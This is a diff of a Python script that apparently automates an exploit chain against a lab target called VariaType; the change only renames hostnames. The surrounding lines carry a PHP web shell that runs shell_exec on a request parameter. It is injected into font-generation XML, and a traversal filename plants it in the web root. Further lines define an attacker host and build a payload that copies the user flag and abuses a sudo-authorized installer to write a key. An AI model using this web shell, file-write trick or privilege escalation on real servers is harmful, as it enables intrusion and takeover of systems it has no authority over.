@@ -24,8 +24,8 @@ from pathlib import Path
 
 HTTP_PORT = int(os.environ.get("VARIATYPE_HTTP_PORT", "18080"))
 SSH_PORT = int(os.environ.get("VARIATYPE_SSH_PORT", "12222"))
-PORTAL = f"http://portal.variatype.test:{HTTP_PORT}"
-PUBLIC = f"http://variatype.test:{HTTP_PORT}"
+PORTAL = f"http://portal.variatype.ttp:{HTTP_PORT}"
+PUBLIC = f"http://variatype.ttp:{HTTP_PORT}"
 HOST_GATEWAY = os.environ.get("VARIATYPE_ATTACKER_HOST", "host.docker.internal")
 ATTACKER_PORT = int(os.environ.get("VARIATYPE_ATTACKER_PORT", "18081"))
 ROOT = Path(__file__).resolve().parents[1]
@@ -178,7 +178,7 @@ VariaType output: <?php echo shell_exec($_REQUEST["cmd"]);?>]]]]><![CDATA[>]]></
         xml = xml.replace(normal_axis, injected_axis, 1)
         xml = xml.replace(
             'filename="VariaType-output.ttf"',
-            'filename="/var/www/portal.variatype.test/public/variatype-shell.php"',
+            'filename="/var/www/portal.variatype.ttp/public/variatype-shell.php"',
             1,
         )
         xml = xml.replace(
@@ -227,7 +227,7 @@ VariaType output: <?php echo shell_exec($_REQUEST["cmd"]);?>]]]]><![CDATA[>]]></
             # archive member itself has no path separators. It records the actual
             # execution UID, copies the User Flag through the Steve boundary, and
             # invokes the sudo-authorized installer to write this test key.
-            shared = "/var/www/portal.variatype.test/public/files"
+            shared = "/var/www/portal.variatype.ttp/public/files"
             payload = (
                 "import shutil,subprocess;"
                 f"open('{shared}/cron_identity.txt','w').write(subprocess.check_output(['id','-un'],text=True));"
